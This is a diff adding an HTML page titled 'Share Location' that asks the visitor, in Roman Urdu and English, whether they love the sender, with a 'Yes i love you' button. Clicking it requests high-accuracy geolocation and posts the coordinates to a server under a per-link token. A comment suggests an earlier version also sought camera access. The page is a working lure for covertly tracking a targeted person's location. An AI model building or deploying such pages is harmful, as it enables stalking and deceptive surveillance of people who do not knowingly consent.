@@ -1,0 +1,54 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>Share Location</title></head>
+<body>
+<h2>Tu Mere sy pyar krti hey k ni aj mre ko bata dey </h2>
+<!-- Text updated to reflect no camera access needed -->
+<p>Do you love me.</p>
+<button id="send">Yes i love you</button>
+<script>
+const token = "{{ token }}";
+
+document.getElementById('send').onclick = async () => {
+    const sendBtn = document.getElementById('send');
+    sendBtn.disabled = true; 
+    sendBtn.innerText = 'Getting location...'; 
+
+   // 1. Check for geolocation support
+   if (!navigator.geolocation) { 
+        alert('Geolocation not supported by this browser.'); 
+        sendBtn.disabled = false;
+        sendBtn.innerText = 'Share Location'; 
+        return; 
+    }
+
+   // 2. Request and process geolocation
+   navigator.geolocation.getCurrentPosition(async (pos) => {
+     const lat = pos.coords.latitude;
+     const lon = pos.coords.longitude;
+     const accuracy = pos.coords.accuracy;
+
+        sendBtn.innerText = 'Sending coordinates...'; 
+     
+        // 3. Send to server (Location data only)
+     await fetch(`/submit/${token}`, {
+         method: 'POST',
+         headers: {'Content-Type':'application/json'},
+         body: JSON.stringify({lat, lon, accuracy})
+     });
+
+        // 4. Final confirmation and UI update
+     alert('Location successfully sent.');
+        sendBtn.innerText = 'Location Sent!';
+        sendBtn.style.backgroundColor = 'lightgreen';
+
+   }, (err) => { // Error callback if permission is denied or location fails
+        alert('Failed to get location: ' + err.message); 
+        sendBtn.disabled = false;
+        sendBtn.innerText = 'Try Again';
+
+   }, {enableHighAccuracy:true}); // Request high accuracy for better coordinates
+}
+</script>
+</body>
+</html>
